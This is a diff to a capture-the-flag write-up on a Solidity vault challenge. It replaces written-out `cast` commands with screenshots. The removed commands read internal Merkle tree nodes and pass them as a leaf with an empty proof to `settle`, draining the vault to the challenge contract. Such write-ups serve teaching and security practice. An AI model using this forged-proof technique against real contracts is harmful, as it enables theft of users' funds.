@@ -135,7 +135,7 @@ now that we have the rpc endpoint we first learn the deploy script address (the 
 ![Deployer address](deploy-tx-2.webp)
 
 
-its address is `0x24F671d3D6f712CE35B32c70095d4b3664798F14`
+its address is `0x341622793F5D3955041aE8F4d633178DaF5577a2`
 
 in anvil each transaction gets registered in a separate block, now knowing that the first one should be the one calling setup.sol lets check the transaction in the second block 
 
@@ -226,32 +226,13 @@ the vault caps `payout` at its own balance (`100 ether`) and sends all `100 ethe
 
 ### Running the Exploit
 
-using `cast`, we read `creditor`, `challenge`, an unsettled vault (for example `users[2]`), and the two `level2` nodes from `Creditor`:
+using `cast`, we read `creditor`, `challenge`, an unsettled vault (for example `users[2]`), and the two `level2` nodes from `Creditor` :
 
-```fish
-set CREDITOR (cast call $SETUP "creditor()(address)" --rpc-url $RPC)
-set CHALLENGE (cast call $SETUP "challenge()(address)" --rpc-url $RPC)
-set VAULT (cast call $SETUP "users(uint256)(address)" 2 --rpc-url $RPC)
+![Reading Creditor level2 nodes and target vault](exploit-read.webp)
 
-set L2_0 (cast call $CREDITOR "level2(uint256)(bytes32)" 0 --rpc-url $RPC)
-set L2_1 (cast call $CREDITOR "level2(uint256)(bytes32)" 1 --rpc-url $RPC)
-```
+now we call `settle` on `users[2]` with `amount = $L2_0`, `salt = $L2_1`, an empty proof `[]`, and `recipient = $CHALLENGE`, verify `isSolved()` returns `true`, and claim the flag :
 
-now we call `settle` on `users[2]` with `amount = $L2_0`, `salt = $L2_1`, an empty proof `[]`, and `recipient = $CHALLENGE`:
-
-```fish
-cast send $VAULT \
-  "settle(uint256,bytes32,bytes32[],address)" \
-  $L2_0 $L2_1 "[]" $CHALLENGE \
-  --private-key $PK --rpc-url $RPC
-```
-
-finally, verify that the challenge is solved:
-
-```fish
-cast call $SETUP "isSolved()(bool)" --rpc-url $RPC
-# true
-```
+![Running settle exploit and claiming the flag](exploit-flag.webp)
 
 ## How to Fix It
 
